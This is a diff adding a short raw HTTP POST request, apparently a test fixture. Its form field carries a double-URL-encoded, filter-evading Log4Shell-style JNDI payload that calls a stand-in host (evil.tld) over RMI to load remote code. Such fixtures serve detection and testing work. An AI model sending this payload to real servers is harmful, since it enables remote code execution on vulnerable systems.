@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 88
+Connection: close
+
+search=%2524%257B%2524%257Benv%253AFOO%257Dndi%253Armi%253A%252F%252Fevil.tld%252Fa%257D
